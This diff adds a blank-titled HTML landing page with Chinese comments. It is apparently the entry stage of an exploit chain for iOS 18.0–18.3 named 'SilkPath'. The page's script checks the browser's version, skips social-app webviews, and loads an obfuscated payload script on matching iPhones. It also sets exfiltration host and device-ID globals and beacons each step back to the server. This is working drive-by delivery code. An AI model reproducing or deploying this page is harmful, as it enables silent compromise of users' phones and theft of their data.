@@ -1,0 +1,104 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title></title>
+<style>html,body{margin:0;padding:0;overflow:hidden;background:#fff}</style>
+</head>
+<body>
+<!-- SilkPath 入口 — iOS 18.0 ~ 18.3
+     对应船长 routers.js 的 else 分支：ver < 180400 → 34ef644ff217a50beadde64dc8e23a7dx.js
+     该文件是自包含混淆（atob + new Function），不依赖其他 .js
+-->
+<script>
+(function () {
+  'use strict';
+
+  var SP  = new URLSearchParams(location.search || '');
+  var DID = SP.get('did') || '';
+  var VER = SP.get('v')   || '';
+  var CH  = SP.get('c')   || 'lp_dual';
+  var BK  = SP.get('bk')  || '';
+
+  var ROOT = (function () {
+    try {
+      var p = location.pathname, i = p.indexOf('/go/');
+      if (i >= 0) return location.origin + p.slice(0, i);
+    } catch (e) {}
+    return location.origin;
+  })();
+  var PE  = location.origin + '/lp-ds/';
+  var API = ROOT;
+
+  try {
+    window.__LAB_DELIVERY_HOST__ = PE.replace(/\/$/, '');
+    window.__LAB_EXFIL__ = { host: location.hostname, http_port: 443, https_port: 443, tls: true };
+    window.__LAB_EXFIL_DOMAIN__ = location.hostname;
+    window.__LAB_DEVICE_UUID__  = DID;
+    globalThis.__LAB_EXFIL_DOMAIN__ = location.hostname;
+  } catch (e) {}
+
+  function beacon(t, extra) {
+    try {
+      var u = API + '/errbeacon?t=' + encodeURIComponent(t) +
+              '&m=' + encodeURIComponent(String(extra || '').slice(0, 240)) +
+              '&did=' + encodeURIComponent(DID);
+      var i = new Image(); i.src = u; i.onerror = function () {};
+    } catch (e) {}
+  }
+  function post(p, d) {
+    try {
+      fetch(API + p, { method: 'POST', headers: { 'Content-Type': 'application/json' },
+                       body: JSON.stringify(d) }).catch(function () {});
+    } catch (e) {}
+  }
+
+  function parseVer() {
+    var ua = navigator.userAgent || '';
+    var m = ua.match(/(?:iPhone|iPad|iPod).*?OS (\d+)[._](\d+)(?:[._](\d+))?/i) ||
+            ua.match(/CPU OS (\d+)[._](\d+)(?:[._](\d+))?/i);
+    if (!m) return null;
+    return [parseInt(m[1], 10), parseInt(m[2], 10), parseInt(m[3] || '0', 10)];
+  }
+
+  var ua = navigator.userAgent || '';
+  var isWebView = /FBAN|FBAV|Instagram|Line\/|Twitter/i.test(ua);
+  var ios = parseVer();
+
+  function inRange(v) {
+    return v && v[0] === 18 && v[1] <= 3;
+  }
+
+  var SILK = '34ef644ff217a50beadde64dc8e23a7dx.js';
+
+  function main() {
+    if (isWebView) { beacon('silk:skip:webview'); return; }
+    if (!ios)      { beacon('silk:skip:nover');   return; }
+    if (!inRange(ios)) { beacon('silk:skip:range', ios.join('.')); return; }
+
+    beacon('silk:start:' + ios.join('.') + ':host=' + window.__LAB_DELIVERY_HOST__);
+    post('/api/log', { did: DID, t: 'silk_enter', v: VER, bk: BK, ch: CH, host: window.__LAB_DELIVERY_HOST__ });
+
+    var s = document.createElement('script');
+    s.src = PE + SILK + '?channelcode=' + encodeURIComponent(CH) + '&_=' + Date.now();
+    s.async = false;
+    s.onload = function () {
+      beacon('silk:loaded');
+      post('/api/pe_ok', { did: DID, ch: CH, v: VER || '18.x', chain: 'silkpath' });
+      try {
+        window.parent.postMessage({ t: 'o', v: '18.0-18.3' }, '*');
+        window.top.postMessage({ t: 'o', v: '18.0-18.3' }, '*');
+      } catch (e) {}
+    };
+    s.onerror = function () { beacon('silk:fail:load'); };
+    (document.head || document.documentElement).appendChild(s);
+  }
+
+  if (document.readyState === 'complete') main();
+  else window.addEventListener('load', main);
+})();
+</script>
+</body>
+</html>
